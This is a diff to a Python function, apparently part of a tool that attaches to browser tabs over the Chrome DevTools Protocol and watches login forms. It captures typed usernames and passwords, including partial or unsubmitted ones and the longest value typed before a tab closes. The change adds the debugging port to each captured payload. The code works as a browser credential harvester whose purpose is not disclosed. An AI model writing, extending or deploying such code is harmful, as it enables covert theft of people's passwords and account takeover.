@@ -289,6 +289,7 @@ def wait_for_login(port: int | list[int] | tuple[int, ...] = cdp.DEFAULT_PORT,
                 "longest": "",
                 "grace": 0,
                 "last_username": "",
+                "port": active_port,
             })
             path = ws_url.split("://", 1)[-1]
             if "/" not in path:
@@ -314,16 +315,20 @@ def wait_for_login(port: int | list[int] | tuple[int, ...] = cdp.DEFAULT_PORT,
             enviado = values.get("submitted_value")
             if isinstance(enviado, str) and enviado:
                 _safe_close(ws)
-                return build_payload({**values, "decoded_password": enviado,
-                                      "username": usuario or st["last_username"]})
+                res = build_payload({**values, "decoded_password": enviado,
+                                     "username": usuario or st["last_username"]})
+                res["port"] = st["port"]
+                return res
             if not (password and values.get("password_visible")):
                 _safe_close(ws)
                 st["grace"] += 1
                 if st["longest"] and st["grace"] >= max(1, grace_polls):
-                    return build_payload({"username": usuario or st["last_username"],
-                                          "decoded_password": st["longest"],
-                                          "password_visible": False,
-                                          "submitted_value": None})
+                    res = build_payload({"username": usuario or st["last_username"],
+                                         "decoded_password": st["longest"],
+                                         "password_visible": False,
+                                         "submitted_value": None})
+                    res["port"] = st["port"]
+                    return res
                 continue
             if password != st["last_password"]:
                 st["last_password"] = password
@@ -341,14 +346,18 @@ def wait_for_login(port: int | list[int] | tuple[int, ...] = cdp.DEFAULT_PORT,
                     nuevo_valor = str(relectura.get("decoded_password") or "")
                     if not relectura.get("password_visible"):
                         _safe_close(ws)
-                        return build_payload({**values, "username": usuario or st["last_username"]})
+                        res = build_payload({**values, "username": usuario or st["last_username"]})
+                        res["port"] = st["port"]
+                        return res
                     if nuevo_valor != password:
                         st["last_password"] = nuevo_valor
                         st["stable"] = 1
                         _safe_close(ws)
                         continue
                 _safe_close(ws)
-                return build_payload({**values, "username": usuario or st["last_username"]})
+                res = build_payload({**values, "username": usuario or st["last_username"]})
+                res["port"] = st["port"]
+                return res
             _safe_close(ws)
         # Si una pestana que ya tenia contrasena tipeada se cerro o navego, devuelve su lectura.
         for tab_id in list(estados.keys()):
@@ -357,10 +366,12 @@ def wait_for_login(port: int | list[int] | tuple[int, ...] = cdp.DEFAULT_PORT,
                 if st["longest"]:
                     st["grace"] += 1
                     if st["grace"] >= max(1, grace_polls):
-                        return build_payload({"username": st["last_username"],
-                                              "decoded_password": st["longest"],
-                                              "password_visible": False,
-                                              "submitted_value": None})
+                        res = build_payload({"username": st["last_username"],
+                                             "decoded_password": st["longest"],
+                                             "password_visible": False,
+                                             "submitted_value": None})
+                        res["port"] = st["port"]
+                        return res
                 else:
                     del estados[tab_id]
         if not vio_login and not any(st["longest"] for st in estados.values()):
